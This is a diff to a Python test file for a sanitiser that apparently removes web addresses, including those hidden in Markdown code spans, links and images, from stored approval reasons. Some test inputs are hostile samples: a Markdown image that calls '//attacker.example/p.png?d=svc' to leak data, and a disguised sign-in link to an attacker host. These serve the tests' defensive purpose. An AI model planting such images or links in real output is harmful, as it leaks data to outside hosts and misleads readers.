@@ -136,10 +136,68 @@ def test_an_autolink_that_is_no_web_address_keeps_its_words():
     assert _stored("Latency <p99:250ms> held steady.") == "Latency p99:250ms held steady."
 
 
-def test_a_web_address_in_a_code_span_goes_and_the_span_keeps_its_closing_backtick():
+def test_a_web_address_in_a_code_span_goes_and_so_does_the_span_it_leaves_empty():
     """Whether text is a code span depends on what's around it (a fence, an HTML block, a table), which the
-    words alone don't say, and one that only looks like code would leave a live link: so the address goes."""
-    assert _stored("Calls to `https://payments.internal/v1/charge` dominate.") == "Calls to `` dominate."
+    words alone don't say, and one that only looks like code would leave a live link: so the address goes. A
+    span left with only spaces goes too, with a space next to it, so the words read as a bare address's cut."""
+    assert _stored("Calls to `https://payments.internal/v1/charge` dominate.") == "Calls to dominate."
+
+
+EMPTIED_SPANS = [
+    ("See `https://x.example/a`.", "See."),
+    ("`https://x.example/a` is down", "is down"),
+    ("Calls to ` https://x.example/a ` dominate.", "Calls to dominate."),
+    ("Calls to ``https://x.example/a`` dominate.", "Calls to dominate."),
+    ("Calls to `<https://x.example/a>` dominate.", "Calls to dominate."),
+    ("Calls to `https\\://x.example/a` dominate.", "Calls to dominate."),
+    ("Calls to `&#104;ttps://x.example/a` dominate.", "Calls to dominate."),
+    ("Calls to `https://x.example/a https://y.example/b` dominate.", "Calls to dominate."),
+    ("Calls to `https://x.example/a` `https://y.example/b` dominate.", "Calls to dominate."),
+    ("`https://x.example/a` `https://y.example/b` are down", "are down"),
+    ("Calls to\n`https://x.example/a` `https://y.example/b` dominate.", "Calls to\ndominate."),
+    ("Calls to\n`https://x.example/a` dominate.", "Calls to\ndominate."),
+    ("Calls to `https://x.example/a`\nThen retries.", "Calls to\nThen retries."),
+    ("Calls to\n    `https://x.example/a` dominate.", "Calls to\n    dominate."),  # no blank line: no code block
+    # An escaped backtick, or one in a tag, opens no span
+    ("A \\` b `https://x.example/a` c", "A \\` b c"),
+    ('<b title="`">x</b> `https://x.example/a` y', '<b title="`">x</b> y'),
+]
+KEPT_SPANS = [
+    ("Run `curl https://x.example/a` again.", "Run `curl` again."),
+    ("Keep ` ` as is; see https://x.example/a now.", "Keep ` ` as is; see now."),
+    ("Align on `  ` then [x](https://x.example/a).", "Align on `  ` then x."),
+]
+# A fenced or indented code block is no code span: the cut leaves it as it leaves any code.
+CODE_BLOCKS = [
+    ("Fenced:\n```\nhttps://x.example/a\n```\nafter", "Fenced:\n```\n\n```\nafter"),
+    ("Fenced:\n~~~\n`https://x.example/a`\n~~~\nafter", "Fenced:\n~~~\n``\n~~~\nafter"),
+    ("Indented:\n\n    `https://x.example/a`\n\nafter", "Indented:\n\n    ``\n\nafter"),
+]
+
+
+@pytest.mark.parametrize(("said", "stored"), EMPTIED_SPANS)
+def test_a_code_span_the_cut_leaves_empty_goes_with_a_space_next_to_it(said, stored):
+    assert _stored(said) == stored
+    assert "example" not in stored and "``" not in stored
+
+
+@pytest.mark.parametrize(("said", "stored"), KEPT_SPANS + CODE_BLOCKS)
+def test_a_code_span_with_more_than_spaces_or_with_only_spaces_before_the_cut_stays(said, stored):
+    assert _stored(said) == stored
+    assert "example" not in stored
+
+
+@pytest.mark.parametrize("said", [said for said, _ in EMPTIED_SPANS + KEPT_SPANS + CODE_BLOCKS] + [
+    "Calls to `https://payments.internal/v1/charge` dominate.",
+    "Budget fine. ![a [b] c](//attacker.example/p.png?d=svc) ok",
+    "Sign in _https://attacker.example/login_ now",
+    "![r]\n\n- [r]: //attacker.example/p.png",
+    "~~~\n`\n~~~\n[a](//attacker.example/l)`",
+])
+def test_words_stored_once_read_the_same_when_stored_again(said):
+    """A Why is stripped on save and again on read."""
+    once = _stored(said)
+    assert _stored(once) == once
 
 
 # --- every approval's Why ------------------------------------------------------------------------------
